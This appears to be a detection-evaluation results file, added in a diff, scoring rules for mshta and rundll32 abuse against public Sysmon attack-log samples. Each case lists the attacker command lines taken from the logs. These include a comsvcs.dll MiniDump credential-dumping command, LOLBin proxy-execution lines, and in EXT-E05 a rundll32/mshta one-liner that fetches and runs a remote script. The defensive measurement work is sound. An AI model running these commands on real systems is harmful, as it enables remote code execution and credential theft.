@@ -1,0 +1,667 @@
+{
+ "all": {
+  "TP": 16,
+  "FN": 4,
+  "excluded": 9,
+  "recall": 0.8,
+  "wilson_95": [
+   0.584,
+   0.9193
+  ]
+ },
+ "by_binary": {
+  "mshta": {
+   "TP": 4,
+   "FN": 1,
+   "excluded": 0,
+   "recall": 0.8,
+   "wilson_95": [
+    0.3755,
+    0.9638
+   ]
+  },
+  "rundll32": {
+   "TP": 15,
+   "FN": 3,
+   "excluded": 0,
+   "recall": 0.8333333333333334,
+   "wilson_95": [
+    0.6078,
+    0.9416
+   ]
+  }
+ },
+ "by_source": {
+  "sbousseaden/EVTX-ATTACK-SAMPLES": {
+   "TP": 12,
+   "FN": 2,
+   "excluded": 1,
+   "recall": 0.8571428571428571,
+   "wilson_95": [
+    0.6006,
+    0.9599
+   ]
+  },
+  "splunk/attack_data": {
+   "TP": 4,
+   "FN": 2,
+   "excluded": 8,
+   "recall": 0.6666666666666666,
+   "wilson_95": [
+    0.3,
+    0.9032
+   ]
+  }
+ },
+ "cases": [
+  {
+   "id": "EXT-E01",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "AutomatedTestingTools/Malware/rundll32_cmd_schtask.evtx",
+   "event_ids": {
+    "1": 8,
+    "3": 0,
+    "7": 0,
+    "11": 5
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R1",
+    "R11",
+    "R6"
+   ],
+   "commands": [
+    "\"C:\\Windows\\System32\\rundll32.exe\" conf3234.dll f8753 d948",
+    "Rundll32.exe shell32.dll,Control_RunDLL C:\\PROGRA~3\\DATAUS~1.DLL 4624665222",
+    "\"C:\\Windows\\SysWOW64\\rundll32.exe\" \"C:\\Windows\\SysWOW64\\shell32.dll\",#44 C:\\PROGRA~3\\DATAUS~1.DLL 4624665222",
+    "rundll32.exe C:\\PROGRA~3\\DATAUS~1.DLL f8755 4624665222",
+    "\"C:\\Windows\\System32\\rundll32.exe\" DATAUS~1.DLL f8755 4624665222 rd"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E02",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "AutomatedTestingTools/Malware/rundll32_hollowing_wermgr_masquerading.evtx",
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-E03",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "AutomatedTestingTools/Malware/sideloading_uacbypass_rundll32_injection_c2.evtx",
+   "event_ids": {
+    "1": 7,
+    "3": 0,
+    "7": 3,
+    "11": 2
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "FN",
+   "rule_ids": [],
+   "commands": [
+    "\"C:\\Windows\\System32\\rundll32.exe\""
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E04",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Credential Access/sysmon_10_1_memdump_comsvcs_minidump.evtx",
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 2,
+    "11": 1
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R8"
+   ],
+   "commands": [
+    "rundll32 C:\\windows\\system32\\comsvcs.dll, MiniDump 4868 C:\\Windows\\System32\\notepad.bin full"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E05",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/exec_persist_rundll32_mshta_scheduledtask_sysmon_1_3_11.evtx",
+   "event_ids": {
+    "1": 4,
+    "3": 3,
+    "7": 0,
+    "11": 1
+   },
+   "binaries": [
+    "mshta",
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "M1",
+    "M2",
+    "R1",
+    "R11"
+   ],
+   "commands": [
+    "rundll32.exe  javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();h=new%%20ActiveXObject(\"WScript.Shell\").run(\"mshta https://hotelesms.com/talsk.txt\",0,true);",
+    "\"C:\\Windows\\System32\\mshta.exe\" https://hotelesms.com/talsk.txt"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E06",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/exec_sysmon_1_11_lolbin_rundll32_openurl_FileProtocolHandler.evtx",
+   "event_ids": {
+    "1": 9,
+    "3": 0,
+    "7": 0,
+    "11": 2
+   },
+   "binaries": [
+    "mshta",
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R11",
+    "R5"
+   ],
+   "commands": [
+    "\"C:\\Windows\\System32\\rundll32.exe\" ieframe.dll,OpenURL c:\\users\\ieuser\\appdata\\local\\temp\\ieframe.url",
+    "rundll32.exe  url.dll,OpenURL file://C:/Windows/system32/calc.exe",
+    "rundll32.exe  url.dll,FileProtocolHandler calc.exe",
+    "rundll32.exe  url.dll,FileProtocolHandler file://C:/Windows/system32/calc.exe",
+    "rundll32.exe  url.dll,FileProtocolHandler file:///C:/programdata/calc.hta",
+    "\"C:\\Windows\\System32\\mshta.exe\" \"C:\\programdata\\calc.hta\" "
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E07",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/exec_sysmon_1_11_lolbin_rundll32_shdocvw_openurl.evtx",
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 0,
+    "11": 4
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R5"
+   ],
+   "commands": [
+    "\"C:\\Windows\\System32\\rundll32.exe\" shdocvw.dll,OpenURL c:\\users\\ieuser\\appdata\\local\\temp\\shdocvw.url"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E08",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/exec_sysmon_1_11_lolbin_rundll32_zipfldr_RouteTheCall.evtx",
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R3"
+   ],
+   "commands": [
+    "\"C:\\Windows\\System32\\rundll32.exe\" zipfldr.dll,RouteTheCall c:\\Windows\\System32\\calc.exe"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E09",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/exec_sysmon_1_lolbin_rundll32_advpack_RegisterOCX.evtx",
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R3"
+   ],
+   "commands": [
+    "\"C:\\Windows\\System32\\rundll32.exe\"  advpack.dll,RegisterOCX c:\\Windows\\System32\\calc.exe"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E10",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/exec_sysmon_1_rundll32_pcwutl_LaunchApplication.evtx",
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R3"
+   ],
+   "commands": [
+    "\"C:\\Windows\\System32\\rundll32.exe\"  pcwutl.dll,LaunchApplication c:\\Windows\\system32\\calc.exe"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E11",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/sysmon_1_11_rundll32_cpl_ostap.evtx",
+   "event_ids": {
+    "1": 4,
+    "3": 0,
+    "7": 0,
+    "11": 1
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R11",
+    "R6"
+   ],
+   "commands": [
+    "\"C:\\Windows\\system32\\rundll32.exe\" Shell32.dll,Control_RunDLL \"C:\\Users\\IEUser\\Downloads\\Invoice@0582.cpl\",",
+    "\"C:\\Windows\\SysWOW64\\rundll32.exe\" \"C:\\Windows\\SysWOW64\\shell32.dll\",#44 \"C:\\Users\\IEUser\\Downloads\\Invoice@0582.cpl\","
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E12",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/sysmon_lolbas_rundll32_zipfldr_routethecall_shell.evtx",
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R11",
+    "R3"
+   ],
+   "commands": [
+    "\"C:\\Windows\\system32\\rundll32.exe\" zipfldr.dll,RouteTheCall shell:::{769f9427-3cc6-4b62-be14-2a705115b7ab}"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E13",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Execution/sysmon_mshta_sharpshooter_stageless_meterpreter.evtx",
+   "event_ids": {
+    "1": 2,
+    "3": 1,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "mshta"
+   ],
+   "outcome": "FN",
+   "rule_ids": [],
+   "commands": [
+    "\"C:\\Windows\\System32\\mshta.exe\" \"C:\\Users\\IEUser\\AppData\\Local\\Microsoft\\Windows\\Temporary Internet Files\\Content.IE5\\S97WTYG7\\update.hta\" "
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E14",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Lateral Movement/LM_DCOM_MSHTA_LethalHTA_Sysmon_3_1.evtx",
+   "event_ids": {
+    "1": 1,
+    "3": 1,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "mshta"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "M5"
+   ],
+   "commands": [
+    "C:\\Windows\\System32\\mshta.exe -Embedding"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-E15",
+   "repo": "sbousseaden/EVTX-ATTACK-SAMPLES",
+   "commit": "4ceed2f4706daf601c212a8f91c113dd85349a2c",
+   "path": "Other/maldoc_mshta_via_shellbrowserwind_rundll32.evtx",
+   "event_ids": {
+    "1": 5,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "mshta",
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "M2",
+    "R1"
+   ],
+   "commands": [
+    "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Users\\Public\\memViewData.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} ",
+    "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\memViewData.jpg,PluginInit"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-S01",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.005/atomic_red_team/mshta_tasks_windows-sysmon.log",
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 1
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-S02",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.005/mshta_in_registry/sysmon3.log",
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-S03",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.007/msiexec-hidewindow-rundll32/hidewndw-rundll32.log",
+   "event_ids": {
+    "1": 3,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-S04",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.011/atomic_red_team/ordinal_windows-sysmon.log",
+   "event_ids": {
+    "1": 10,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R1"
+   ],
+   "commands": [
+    "rundll32.exe  C:\\AtomicRedTeam\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll, #2 ",
+    "rundll32.exe  C:\\AtomicRedTeam\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll #2 ",
+    "rundll32.exe  C:\\AtomicRedTeam\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll,#2 ",
+    "rundll32.exe  C:\\AtomicRedTeam\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll                                                                                                                                             #2blahblah "
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-S05",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.011/random_dll_extension/random_dll_rundll32.log",
+   "event_ids": {
+    "1": 4,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "FN",
+   "rule_ids": [],
+   "commands": [
+    "\"C:\\Windows\\system32\\rundll32.exe\" .\\abcds.dba,MessageBoxThread",
+    "\"C:\\Windows\\system32\\rundll32.exe\" .\\abcds.dba,RAFlush",
+    "\"C:\\Windows\\system32\\rundll32.exe\" .\\abcds.dba,DllMain",
+    "\"C:\\Windows\\system32\\rundll32.exe\" .\\abcds.dba,MessageBoxThread"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-S06",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.011/rundll32_dll_in_temp/rundll32_tmp.log",
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R1"
+   ],
+   "commands": [
+    "rundll32.exe  C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\tmp12345.dll,MessageBoxThread",
+    "rundll32.exe  C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\tmp12345.dll"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-S07",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.011/rundll32_random_dll_ext/rundll32_random_ext.log",
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R1"
+   ],
+   "commands": [
+    "c:\\windows\\system32\\rundll32.exe \"c:\\qhccl\\xmfav.max\",RAFlush C:\\Users\\user\\AppData\\Local\\Temp\\2\\vequmgb.exe"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-S08",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.011/snapattack/snapattack.log",
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 1,
+    "11": 1
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R1"
+   ],
+   "commands": [
+    "\"C:\\Windows\\system32\\rundll32.exe\" C:\\Users\\Public\\Documents\\wmipdpa.dll ControlTrace -Embedding -k DcomLaunch"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-S09",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1218.011/update_per_user_system/rundll32_updateperusersystem.log",
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "FN",
+   "rule_ids": [],
+   "commands": [
+    "rundll32.exe  user32.dll,UpdatePerUserSystemParameters"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EXT-S10",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/suspicious_behaviour/windows_lolbas_risk/lolbin_mshta_child.log",
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-S11",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/suspicious_behaviour/windows_lolbas_risk/lolbin_mshta_inline_hta.log",
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-S12",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/suspicious_behaviour/windows_lolbas_risk/lolbin_mshta_spawn.log",
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-S13",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/suspicious_behaviour/windows_lolbas_risk/lolbin_mshta_url_in_cmd.log",
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EXT-S14",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/suspicious_behaviour/windows_lolbas_risk/lolbin_rundll32.log",
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  }
+ ]
+}
